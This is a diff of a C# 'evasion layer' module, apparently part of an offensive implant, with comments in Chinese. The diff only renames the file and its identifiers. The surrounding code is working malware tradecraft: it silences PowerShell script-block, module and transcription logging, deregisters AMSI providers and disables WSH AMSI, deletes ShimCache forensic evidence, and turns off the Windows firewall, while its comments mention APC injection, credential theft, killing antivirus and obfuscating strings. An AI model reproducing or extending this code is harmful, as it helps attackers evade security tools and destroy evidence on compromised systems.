@@ -1,10 +1,10 @@
-// YjEvasion4.cs，对抗层第四批：日志静默 / AMSI provider 注销 / APC 注入 / 反取证
+// YjEvasionForensics.cs，对抗层第四批：日志静默 / AMSI provider 注销 / APC 注入 / 反取证
 //
 // 分工
 //   YjEvasion.cs  = 启动期门禁 + 内存补丁 + 基础环境检测
-//   YjEvasion2.cs = 深度反分析 / 持久化 / 痕迹清理 / CreateRemoteThread 注入
-//   YjEvasion3.cs = ETW / PEB / 凭据 / 账户 / 杀软枚举与终止
-//   YjEvasion4.cs = 本文件，补前三批漏掉的四类硬对抗
+//   YjEvasionDeep.cs = 深度反分析 / 持久化 / 痕迹清理 / CreateRemoteThread 注入
+//   YjEvasionCred.cs = ETW / PEB / 凭据 / 账户 / 杀软枚举与终止
+//   YjEvasionForensics.cs = 本文件，补前三批漏掉的四类硬对抗
 //                   ① PowerShell 三类日志（脚本块 / 模块 / 转录）
 //                   ② AMSI provider 注册项，让 AMSI 在进程外也失效
 //                   ③ APC 注入，不建远程线程
@@ -12,7 +12,7 @@
 //
 // 每条都提供反向操作（action=on / restore），操作员能收拾现场。
 // 需要管理员的先判 Evasion.IsElv()，不给就明确报错，不静默失败。
-// 敏感字符串全部走 YjStrings4.K* + Evasion.Dec()，产物里不留明文。
+// 敏感字符串全部走 YjStringsForensics.K* + Evasion.Dec()，产物里不留明文。
 // 语言限制：csc 4.0 只到 C# 5，禁 async/await、字符串插值、nameof。
 
 using System;
@@ -24,7 +24,7 @@ using Microsoft.Win32;
 
 namespace Yj
 {
-    public static class Evasion4
+    public static class EvasionForensics
     {
         // ============================================================ 助手 ==
         static string D(string b64) { return Evasion.Dec(b64); }
@@ -166,11 +166,11 @@ namespace Yj
             // (键路径, 值名, 目标 DWORD)
             string[][] items = new string[][]
             {
-                new string[] { D(YjStrings4.K01), D(YjStrings4.K02), "0" },
-                new string[] { D(YjStrings4.K01), D(YjStrings4.K03), "0" },
-                new string[] { D(YjStrings4.K04), D(YjStrings4.K05), "0" },
-                new string[] { D(YjStrings4.K06), D(YjStrings4.K07), "0" },
-                new string[] { D(YjStrings4.K06), D(YjStrings4.K08), "0" }
+                new string[] { D(YjStringsForensics.K01), D(YjStringsForensics.K02), "0" },
+                new string[] { D(YjStringsForensics.K01), D(YjStringsForensics.K03), "0" },
+                new string[] { D(YjStringsForensics.K04), D(YjStringsForensics.K05), "0" },
+                new string[] { D(YjStringsForensics.K06), D(YjStringsForensics.K07), "0" },
+                new string[] { D(YjStringsForensics.K06), D(YjStringsForensics.K08), "0" }
             };
 
             int done = 0;
@@ -207,12 +207,12 @@ namespace Yj
             // 让后续转录静默失败（比删键更隐蔽，不会触发策略变更审计）。
             try
             {
-                using (RegistryKey k = Registry.LocalMachine.OpenSubKey(D(YjStrings4.K06), true))
+                using (RegistryKey k = Registry.LocalMachine.OpenSubKey(D(YjStringsForensics.K06), true))
                 {
                     if (k != null)
                     {
-                        if (enable) k.DeleteValue(D(YjStrings4.K09), false);
-                        else k.SetValue(D(YjStrings4.K09), @"C:\Windows\Temp\.", RegistryValueKind.String);
+                        if (enable) k.DeleteValue(D(YjStringsForensics.K09), false);
+                        else k.SetValue(D(YjStringsForensics.K09), @"C:\Windows\Temp\.", RegistryValueKind.String);
                         sb.AppendLine("  [OK]   OutputDirectory → " +
                                       (enable ? "已删除" : @"C:\Windows\Temp\."));
                     }
@@ -243,7 +243,7 @@ namespace Yj
                 return "需要管理员权限才能改 HKLM\\SOFTWARE\\Microsoft\\AMSI\\Providers\n" +
                        "（当前是普通用户）";
 
-            string src = D(YjStrings4.K10);
+            string src = D(YjStringsForensics.K10);
             const string bak = @"SOFTWARE\yj_amsi_backup";
             var sb = new StringBuilder();
             sb.AppendLine("===== AMSI Provider " + (restore ? "恢复" : "注销") + " =====");
@@ -300,11 +300,11 @@ namespace Yj
                 // 顺手关 Windows Script Host 的 AMSI 开关（另一条独立路径）
                 try
                 {
-                    using (RegistryKey k = Registry.LocalMachine.CreateSubKey(D(YjStrings4.K11)))
+                    using (RegistryKey k = Registry.LocalMachine.CreateSubKey(D(YjStringsForensics.K11)))
                     {
                         if (k != null)
                         {
-                            k.SetValue(D(YjStrings4.K12), 0, RegistryValueKind.DWord);
+                            k.SetValue(D(YjStringsForensics.K12), 0, RegistryValueKind.DWord);
                             sb.AppendLine("  [OK]   Windows Script\\Settings\\AmsiEnable → 0");
                         }
                     }
@@ -357,9 +357,9 @@ namespace Yj
 
                 try
                 {
-                    using (RegistryKey k = Registry.LocalMachine.OpenSubKey(D(YjStrings4.K11), true))
+                    using (RegistryKey k = Registry.LocalMachine.OpenSubKey(D(YjStringsForensics.K11), true))
                     {
-                        if (k != null) k.DeleteValue(D(YjStrings4.K12), false);
+                        if (k != null) k.DeleteValue(D(YjStringsForensics.K12), false);
                     }
                     sb.AppendLine("  [OK]   Windows Script\\Settings\\AmsiEnable 已删除");
                 }
@@ -695,19 +695,19 @@ namespace Yj
                 try
                 {
                     using (RegistryKey k = Registry.LocalMachine.OpenSubKey(
-                        D(YjStrings4.K26), true))
+                        D(YjStringsForensics.K26), true))
                     {
                         if (k == null)
                         {
                             sb.AppendLine("ShimCache : 键不存在（可能已清理）");
                         }
-                        else if (k.GetValue(D(YjStrings4.K27)) == null)
+                        else if (k.GetValue(D(YjStringsForensics.K27)) == null)
                         {
                             sb.AppendLine("ShimCache : AppCompatCache 值已不存在");
                         }
                         else
                         {
-                            k.DeleteValue(D(YjStrings4.K27), false);
+                            k.DeleteValue(D(YjStringsForensics.K27), false);
                             sb.AppendLine("ShimCache : [OK] AppCompatCache 值已删除");
                         }
                     }
@@ -764,8 +764,8 @@ namespace Yj
                     // 先把 hive 从注册表卸载（如果被挂载过）
                     try
                     {
-                        Util.RunCapture(SysExe(D(YjStrings4.K21)),
-                            "unload HKLM\\" + D(YjStrings4.K24), 8000);
+                        Util.RunCapture(SysExe(D(YjStringsForensics.K21)),
+                            "unload HKLM\\" + D(YjStringsForensics.K24), 8000);
                     }
                     catch (Exception) { }
 
@@ -806,7 +806,7 @@ namespace Yj
                 {
                     string appData = Environment.GetFolderPath(
                         Environment.SpecialFolder.ApplicationData);
-                    string dir = Path.Combine(appData, D(YjStrings4.K13));
+                    string dir = Path.Combine(appData, D(YjStringsForensics.K13));
                     if (Directory.Exists(dir))
                     {
                         scanned++;
@@ -823,7 +823,7 @@ namespace Yj
                     {
                         foreach (string u in Directory.GetDirectories(users))
                         {
-                            string d2 = Path.Combine(u, @"AppData\Roaming\" + D(YjStrings4.K13));
+                            string d2 = Path.Combine(u, @"AppData\Roaming\" + D(YjStringsForensics.K13));
                             if (!Directory.Exists(d2)) continue;
                             scanned++;
                             foreach (string f in Directory.GetFiles(d2, "*.txt"))
@@ -860,7 +860,7 @@ namespace Yj
         public static string Y5(string action)
         {
             var sb = new StringBuilder();
-            string netsh = SysExe(D(YjStrings4.K28));
+            string netsh = SysExe(D(YjStringsForensics.K28));
 
             if (action == "status" || action.Length == 0)
             {
@@ -882,7 +882,7 @@ namespace Yj
             bool on = (action == "on");
             sb.AppendLine("===== 防火墙 " + (on ? "开启" : "关闭") + " =====");
             sb.AppendLine(Util.RunCapture(netsh,
-                on ? D(YjStrings4.K30) : D(YjStrings4.K29), 20000));
+                on ? D(YjStringsForensics.K30) : D(YjStringsForensics.K29), 20000));
             sb.AppendLine("---- 结果 ----");
             sb.AppendLine(Util.RunCapture(netsh, "advfirewall show allprofiles state", 15000));
             if (!on)
